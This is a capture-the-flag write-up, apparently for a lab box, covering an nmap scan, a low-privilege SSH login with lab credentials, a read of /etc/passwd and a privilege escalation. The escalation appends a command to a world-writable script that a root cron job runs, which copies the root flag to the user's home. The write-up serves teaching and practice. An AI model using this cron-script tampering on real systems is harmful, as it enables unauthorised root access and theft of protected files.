@@ -1,0 +1,79 @@
+Scheduled Sabotage Writeup
+
+We’re given an IP address, so we start with  an nmap scan, to see what services are exposed to the outside world, and what version they run : 
+	nmap -sV 52.212.7.153
+	
+	PORT   STATE SERVICE VERSION
+	22/tcp open  ssh     OpenSSH 10.2 (protocol 2.0)
+	80/tcp open  http    nginx
+
+We see that a web server is running on port 80, so we start by visiting the website they serve.
+Here we learn that we’ve been hired to see if there is any privilege escalation possibility, so we’re given an access to low privilege account :
+
+	ssh analyst@52.212.7.153
+ 	Username: analyst
+ 	Password: security2026
+
+Once we have a terminal, we start by listing the files in the current directory, nothing interesting.
+Then we try to read the /etc/passwd file to discover the other users, we can :
+
+	root:x:0:0:root:/root:/bin/sh
+	bin:x:1:1:bin:/bin:/sbin/nologin
+	daemon:x:2:2:daemon:/sbin:/sbin/nologin
+	lp:x:4:7:lp:/var/spool/lpd:/sbin/nologin
+	sync:x:5:0:sync:/sbin:/bin/sync
+	shutdown:x:6:0:shutdown:/sbin:/sbin/shutdown
+	halt:x:7:0:halt:/sbin:/sbin/halt
+	mail:x:8:12:mail:/var/mail:/sbin/nologin
+	news:x:9:13:news:/usr/lib/news:/sbin/nologin
+	uucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin
+	cron:x:16:16:cron:/var/spool/cron:/sbin/nologin
+	ftp:x:21:21::/var/lib/ftp:/sbin/nologin
+	sshd:x:22:22:sshd:/dev/null:/sbin/nologin
+	games:x:35:35:games:/usr/games:/sbin/nologin
+	ntp:x:123:123:NTP:/var/empty:/sbin/nologin
+	guest:x:405:100:guest:/dev/null:/sbin/nologin
+	nobody:x:65534:65534:nobody:/:/sbin/nologin
+	nginx:x:100:101:nginx:/var/lib/nginx:/sbin/nologin
+	analyst:x:1000:1000::/home/analyst:/bin/sh
+
+We see a guest account with UID 405 and GID 100, the convention is that any UID or GID below 1000 is reserved for system account, so maybe this is a good entry point (it will not be of any use in the end, but it is worth noting).
+I return to the website served by the webserver on port 80 and learn that I should find two flags :
+	
+	flag-user.txt
+	flag-root.txt
+
+I use the find command for the user flag :
+
+	find / -name "flag-user.txt"
+
+which locate it at :
+
+	/opt/backup-manager/data/flag-user.txt
+
+I try to read it with the cat command, which I can, so I have the user flag.
+
+Then I try to check cronjobs so I run the command :
+	
+	cat /etc/crontab
+
+which give the result :
+
+* * * * *  root /bin/sh /opt/backup-manager/scripts/system_check.sh >> /var/log/maintenance/system_check.log 2>&1
+
+I first try to read the script run as root with the cat command, which I can :
+	
+#!/bin/sh
+#System Health Check Script
+#Runs periodically to monitor system status
+echo "[$(date)] Starting system check…"
+df -h > /tmp/disk_status.txt 2>/dev/null
+echo "[$(date)] Disk check complete."
+echo "[$(date)] System check finished."
+
+Since it is run by root, if I can add a line that read the root flag and write it to a file readable by me in my user directory, I will finish this CTF so I try the command :
+
+	echo "cat /root/flag-root.txt >> /home/analyst/flag.txt" >> /opt/backup-manager/scripts/system_check.sh
+
+which runs without problem, I check that the line has been added to the script with the cat command which tell me that all went well. Now I just have to wait for the file flag.txt to appear in my home directory and read it,
+which happened quickly. I read it with the cat command and now I have the root flag.
